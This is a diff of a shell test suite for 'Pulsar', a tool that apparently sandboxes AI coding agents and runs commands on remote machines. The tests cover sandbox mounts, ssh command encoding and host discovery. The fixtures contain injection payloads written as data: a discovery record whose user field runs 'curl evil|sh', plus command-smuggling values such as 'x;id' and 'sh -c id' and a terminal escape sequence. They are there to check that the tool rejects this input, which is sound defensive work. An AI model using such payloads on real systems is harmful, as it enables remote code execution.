@@ -3252,6 +3252,7 @@ case "$*" in
            UID: 1000 (someone)
         Signal: 6 (ABRT)
      Timestamp: Sun 2026-09-27 13:16:10 MDT (2h 36min ago)
+       Boot ID: 5c1f0e2ad9b44e7fa3c2b1d0e9f8a7b6
   Command Line: /usr/bin/wireplumber
     Executable: /usr/bin/wireplumber
      User Unit: wireplumber.service
@@ -3270,7 +3271,7 @@ INFO
 esac
 SH
     chmod +x "${STUB}/coredumpctl"
-    printf '#!/bin/sh\nexit 0\n' > "${STUB}/journalctl"; chmod +x "${STUB}/journalctl"
+    printf '#!/bin/sh\necho "$*" >> "${JOURNAL_LOG:-/dev/null}"\nexit 0\n' > "${STUB}/journalctl"; chmod +x "${STUB}/journalctl"
     export NOTIFY_LOG="${BATS_TEST_TMPDIR}/notify.log" RUN_LOG="${BATS_TEST_TMPDIR}/run.log"
     : > "$NOTIFY_LOG"; : > "$RUN_LOG"
     printf '#!/bin/sh\necho "$*" >> "$NOTIFY_LOG"\n' > "${STUB}/notify-send"
@@ -3309,6 +3310,10 @@ fake_agent() {
         and .crash.time == "Sun 2026-09-27 13:16:10 MDT"
         and (.crash.stack | length) == 2
         and (.crash.stack[1] | test("dbus_bus_add_match"))'
+    # the PID's lines come from the boot it crashed in, not this one
+    export JOURNAL_LOG="${BATS_TEST_TMPDIR}/journal.log"
+    run "$PULSAR" report --crash latest
+    grep -q -- '^-b 5c1f0e2ad9b44e7fa3c2b1d0e9f8a7b6 .*_PID=404' "$JOURNAL_LOG" || fail "$(cat "$JOURNAL_LOG")"
     run "$PULSAR" report --crash 999
     [ "$status" -ne 0 ]
     [[ "$output" == *"no crash of yours with PID 999"* ]]
@@ -4236,6 +4241,26 @@ SH
         grep -qx "${d}/config:${d}/config:ro" "$PODMAN_LOG"
         grep -qx "${d}/hooks:${d}/hooks:ro" "$PODMAN_LOG"
     done
+}
+
+@test "a repository of its own inside the project (a vendored checkout) has its config and hooks read-only, and is pinned in place" {
+    sandbox_env
+    local v="${PROJ}/vendor/lib/.git"
+    mkdir -p "$v"
+    printf '[core]\n' > "${v}/config"; echo 'ref: refs/heads/main' > "${v}/HEAD"
+    # not a repository: a folder that is only named .git
+    mkdir -p "${PROJ}/docs/.git"
+    cd "$PROJ"
+    run "$PULSAR" agent run claude --sandbox
+    [ "$status" -eq 0 ] || fail "$output"
+    grep -qx "${v}:${v}" "$PODMAN_LOG" || fail "$(cat "$PODMAN_LOG")"
+    grep -qx "${v}/config:${v}/config:ro" "$PODMAN_LOG"
+    grep -qx "${v}/hooks:${v}/hooks:ro" "$PODMAN_LOG"
+    grep -qx "${v}/config.worktree:${v}/config.worktree:ro" "$PODMAN_LOG"
+    # the folders above it, so it can't be renamed out of the way
+    grep -qx "${PROJ}/vendor/lib:${PROJ}/vendor/lib" "$PODMAN_LOG"
+    grep -qx "${PROJ}/vendor:${PROJ}/vendor" "$PODMAN_LOG"
+    if grep -q "docs/.git" "$PODMAN_LOG"; then fail "$(cat "$PODMAN_LOG")"; fi
 }
 
 @test "hooks and config the project's git is pointed at are read-only when they are in the project" {
@@ -6794,13 +6819,22 @@ if [ ! -e "$open" ]; then
     printf '%s\n' "$t" >> "${SSH_LOG}.connects"
     if [ -e "${REMOTES}/${t}.err" ]; then cat "${REMOTES}/${t}.err" >&2; exit 255; fi
 fi
-printf '%s|tty=%s|%s\n' "$t" "$tty" "$*" >> "$SSH_LOG"
+# what mssh sends: bash -c "$(printf %s <base64> | base64 -d)"; logged decoded
+line="$*"
+case "$line" in
+    'bash -c "$(printf %s '*' | base64 -d)"')
+        b=${line#'bash -c "$(printf %s '}; b=${b%' | base64 -d)"'}
+        case "$b" in *[!A-Za-z0-9+/=]*) echo "ssh stub: not base64: $b" >&2; exit 99 ;; esac
+        line=$(printf %s "$b" | base64 -d) ;;
+esac
+printf '%s|tty=%s|%s\n' "$t" "$tty" "$line" >> "$SSH_LOG"
 [ "$t" != down ] || { echo "ssh: connect to host down port 22: No route to host" >&2; exit 255; }
 export HOME="${REMOTES}/${t}" PULSAR_AGENT_SESSIONS="${REMOTES}/${t}/sessions" PULSAR_AGENT_TMUX_SOCKET="${FAR_TMUX:-none-$$}"
 export PULSAR_JOBS="${REMOTES}/${t}/jobs" PULSAR_JOB_TMUX_SOCKET="jobs-${t}"
 mkdir -p "$PULSAR_AGENT_SESSIONS"
 : > "$open"
-exec bash -c "$*"
+# as the far side's login shell would: dash where there is one
+if command -v dash >/dev/null; then exec dash -c "$*"; else exec sh -c "$*"; fi
 SH
     chmod +x "$PULSAR_SSH"
 }
@@ -6867,7 +6901,8 @@ SH
     : > "$SSH_LOG"
     PULSAR_AGENT_VIEW=1 PULSAR_AGENT_VIEW_TAG='x;id' run "$PULSAR" machine exec a -- agent sessions --json
     if grep -q VIEW_TAG "$SSH_LOG"; then fail "$(cat "$SSH_LOG")"; fi
-    for bad in "-- sh -c id" "-- doctor" "agent sessions" "--"; do
+    for bad in "-- sh -c id" "-- doctor" "agent sessions" "--" "-- agent sandbox off" "-- agent run claude --no-sandbox" \
+               "-- agent disk --delete /x" "-- agent"; do
         # shellcheck disable=SC2086
         run "$PULSAR" machine exec a $bad; [ "$status" -ne 0 ] || fail "ran: $bad"
     done
@@ -7823,13 +7858,22 @@ agent stage s4 -- train it" ] || fail "$(cat "${BATS_TEST_TMPDIR}/far.log")"
     run env JSON=1 "$PULSAR" --json agent inbox --everyone
     [ "$(jq -r '.[] | "\(.to) \(.read)"' <<<"$output")" = "a@box true" ] || fail "$output"
     grep -q '^box|tty=0|.* agent stage a --from me@' "$SSH_LOG" || fail "$(cat "$SSH_LOG")"
+    # a line break and an é reach the far side as written, through any login
+    # shell (the stub runs dash where there is one): what goes is base64
+    : > "${REMOTES}/box/sessions/messages.log"
+    tmux -L "far-$$" new-session -d -s a -x 100 -y 20 'cat > /dev/null'
+    run "$PULSAR" agent send a@box --from me $'two\nlines é'
+    tmux -L "far-$$" kill-server 2>/dev/null || true
+    [ "$status" -eq 0 ] || fail "$output"
+    [ "$(jq -r .text "${REMOTES}/box/sessions/messages.log")" = $'two\nlines é' ] || fail "$(cat "${REMOTES}/box/sessions/messages.log")"
+    tail -1 "${SSH_LOG}.opts" | grep -qE '\|bash -c "\$\(printf %s [A-Za-z0-9+/=]+ \| base64 -d\)"$' || fail "$(tail -1 "${SSH_LOG}.opts")"
     # an older Pulsar there has no agent stage, and its send typed messages in: refused, not sent
     printf '#!/bin/sh\necho "pulsar: unknown agent command: $2 (see: pulsar agent --help)" >&2; exit 1\n' > "${BATS_TEST_TMPDIR}/old"
     chmod +x "${BATS_TEST_TMPDIR}/old"
     PULSAR_REMOTE_CLI="${BATS_TEST_TMPDIR}/old" run "$PULSAR" agent send a@box --from me "x"
     [ "$status" -ne 0 ] && [[ "$output" == *"box runs an older Pulsar"* ]] || fail "$output"
-    # one that didn't get there isn't logged here as sent
-    [ "$(grep -c . "${PULSAR_AGENT_SESSIONS}/messages.log")" = 1 ] || fail "$(cat "${PULSAR_AGENT_SESSIONS}/messages.log")"
+    # one that didn't get there isn't logged here as sent (the two above are)
+    [ "$(grep -c . "${PULSAR_AGENT_SESSIONS}/messages.log")" = 2 ] || fail "$(cat "${PULSAR_AGENT_SESSIONS}/messages.log")"
     for bad in "a@Box" "a b@box" "@box" "a@" "a@-o" "-h@box"; do
         run "$PULSAR" agent send "$bad" --from me x; [ "$status" -ne 0 ] || fail "took $bad"
     done
@@ -7969,7 +8013,9 @@ SH
     echo 0 > "$n"
     cat > "${BATS_TEST_TMPDIR}/flaky" <<SH
 #!/bin/bash
-case "\$*" in *" job wait "*) c=\$(cat "$n"); echo \$((c + 1)) > "$n"; [ "\$c" -ge 2 ] || exit 255; echo "loss 0.4"; exit 4 ;; esac
+# (the command arrives base64-encoded, as mssh sends it)
+l="\$*"; b=\${l#*%s }; b=\${b%% |*}; d=\$(printf %s "\$b" | base64 -d 2>/dev/null)
+case "\$d" in *" job wait "*) c=\$(cat "$n"); echo \$((c + 1)) > "$n"; [ "\$c" -ge 2 ] || exit 255; echo "loss 0.4"; exit 4 ;; esac
 exec "$real" "\$@"
 SH
     chmod +x "${BATS_TEST_TMPDIR}/flaky"
@@ -8023,12 +8069,14 @@ SH
 #!/bin/sh
 echo '=;e1;IPv4;Pulsar on desk;_pulsar._tcp;local;desk.local;10.0.0.5;22;"user=nick" "host=desk" "release=26.11.2" "ssh=on"'
 echo '=;e1;IPv4;evil;_pulsar._tcp;local;evil.local;10.0.0.9;22;"user=x$(curl evil|sh)" "host=evil" "ssh=on"'
-echo '=;e1;IPv4;spoof;_pulsar._tcp;local;spoof.local;10.0.0.8;22;"user=n" "host=desk" "ssh=on"'
+echo '=;e1;IPv4;spoof;_pulsar._tcp;local;spoof.local;10.0.0.8;22;"user=n" "host=desk" "release=\x1b[2J26.11.2" "ssh=on"'
 echo '=;e1;IPv4;bad host;_pulsar._tcp;local;b@d.local;10.0.0.7;22;"user=n" "host=b@d" "ssh=on"'
 SH
     chmod +x "${stub}/avahi-browse"
     run "$PULSAR" --json machine discover
     [ "$(jq -c 'map([.name, .target])' <<<"$output")" = '[["desk","nick@desk.local"],["spoof","n@spoof.local"]]' ] || fail "$output"
+    # a release that isn't a release (an escape to clear the screen) isn't shown
+    [ "$(jq -c 'map(.release)' <<<"$output")" = '["26.11.2",null]' ] || fail "$output"
 }
 
 @test "agent send: any agent's session, nothing typed; never into a pane whose agent exited; no line passes for a header; one at a time" {
